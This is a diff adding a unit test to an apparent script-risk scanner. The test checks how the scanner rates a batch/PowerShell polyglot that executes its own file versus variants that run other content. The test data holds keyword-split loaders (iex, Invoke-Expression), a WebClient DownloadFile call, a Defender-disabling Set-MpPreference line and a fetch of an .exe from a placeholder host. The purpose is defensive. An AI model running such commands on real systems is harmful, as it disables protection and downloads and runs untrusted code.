@@ -197,6 +197,25 @@ class Scripts(unittest.TestCase):
             with self.subTest(name, text=text[:30], harmful=True):
                 self.assertIn(reason, why(rate(name, text)))
 
+    def test_a_batch_file_that_hands_its_own_file_to_powershell(self):
+        """vcpkg-init.cmd of Visual Studio: a batch file and a PowerShell script in one. Nothing is built: all of it can be read."""
+        fly = 'builds and runs code on the fly'
+        text = ('@(echo off) > $null\nif #ftw NEQ \'\' goto :init\n$wc = New-Object net.web~~client\n$wc.Download~~File($url, $path)\n'
+                '& $tool bootstrap-standalone\n' + '# what the tool is for, and how to call it\n' * 10 + 'return\n<#\n:init\npower~~shell.exe -NoProfile -Command "%s"\nEXIT /B\n#>\n')
+        for own in ('i~~ex (get-content \\"%~dfp0\\" -raw)#', "i~~ex (gc '%~f0' -raw)", 'invoke-exp~~ression (get-content -raw -literalpath \\"%~f0\\");',
+                    'i~~ex (gc $PSCommandPath -raw)'):
+            with self.subTest(own):
+                r = rate('a.cmd', text % own)
+                self.assertNotIn(fly, why(r))
+                self.assertEqual(r['level'], 'low', why(r))
+        for other in ('i~~ex (get-content \\"%~dp0b.txt\\" -raw)#', 'i~~ex (gc \\"%~f0:b\\" -raw)', 'i~~ex (gc \\"%~f0\\" -raw).Substring(900)',
+                      'i~~ex ((gc \\"%~f0\\" -raw) -replace \\"#\\",\\"\\")', 'i~~ex (gc \\"%~f0\\" -raw) -replace \\"#\\"',
+                      'i~~ex (gc \\"%~f0.txt\\" -raw)', 'i~~ex ($a)', 'i~~ex (gc \\"%~f0\\" -raw); i~~ex ($a)'):
+            with self.subTest(other, harmful=True):
+                self.assertIn(fly, why(rate('a.cmd', text % other)))
+        r = rate('a.cmd', text.replace('$wc.Download~~File($url, $path)', 'Set-MpPref~~erence -DisableRealtime~~Monitoring $true') % "i~~ex (gc '%~f0' -raw)")
+        self.assertNotEqual(r['level'], 'low', why(r))                          # (what it hands over is rated as before)
+
     def test_a_large_program_and_a_padded_script(self):
         words = plain('var n={"invoke-webreq~~uest":1,"downloadst~~ring":1,"invoke-exp~~ression":1,"i~~ex":1};fetch("https://h.invalid/a.exe");')
         self.assertEqual(rate('main.js', words + 'var a=1;' * 60_000)['level'], 'low')
